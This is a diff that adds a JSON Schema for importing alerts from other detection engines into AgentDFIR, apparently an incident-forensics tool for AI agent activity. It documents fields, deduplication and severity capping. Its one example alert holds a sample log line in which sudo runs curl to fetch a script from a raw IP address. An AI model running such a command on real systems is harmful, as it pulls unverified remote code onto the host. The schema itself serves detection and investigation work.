@@ -1,0 +1,25 @@
+{
+  "$schema": "https://json-schema.org/draft/2020-12/schema",
+  "$id": "https://efij.github.io/AgentDFIR/schemas/external-alert-v1.json",
+  "title": "AgentDFIR external alert import, version 1",
+  "description": "One alert from another detection engine, one JSON object per line (format name external-alert-v1). `agentdfir collect --external-log <file>` seals the file as received; `agentdfir analyze` imports each alert as an EXTERNAL_ALERT finding with source_kind external_alert and proof_grade external_unverified. The same alert (same SHA-256 of its JSON text) yields one finding however often it is delivered. The adapter also reads a minimal OCSF Detection Finding (class_uid 2004): time, metadata.product.name/version, finding_info.analytic.uid or finding_info.uid, finding_info.analytic.name or finding_info.title, severity or severity_id, device.hostname, raw_data. Unknown properties are kept as received and ignored.",
+  "type": "object",
+  "required": ["engine", "rule_id", "time"],
+  "properties": {
+    "engine": {"type": "string", "minLength": 1, "description": "Name of the engine that raised the alert."},
+    "engine_version": {"type": "string"},
+    "rule_id": {"type": "string", "minLength": 1, "description": "The engine's own rule identifier."},
+    "rule_name": {"type": "string"},
+    "severity": {"type": "string", "description": "critical, high, medium, low or info. AgentDFIR maps critical and high to HIGH, never above: the alert is the engine's claim, not a verified finding."},
+    "time": {"type": "string", "description": "When the alert fired, RFC 3339 (other timestamp shapes the endpoint adapters accept are read too)."},
+    "host": {"type": "string"},
+    "raw_ref": {"type": "string", "description": "Where the engine read the source record (file:line, index/document id). Recorded, not followed."},
+    "raw": {
+      "type": "object",
+      "description": "The source record as the engine received it. When raw.full_log, raw.message or raw.event.original holds the original log line, AgentDFIR uses it to link the alert to that line when the line is sealed in the same case: one record, never two witnesses."
+    }
+  },
+  "examples": [
+    {"engine": "example-edr", "engine_version": "2.3.1", "rule_id": "EDR-1001", "rule_name": "Agent CLI spawned curl to raw IP", "severity": "high", "time": "2026-10-25T10:00:05Z", "host": "web-01", "raw_ref": "auth.log:2", "raw": {"message": "Oct 25 10:00:05 web-01 sudo: deploy : COMMAND=/usr/bin/curl -s http://203.0.113.9/x.sh"}}
+  ]
+}
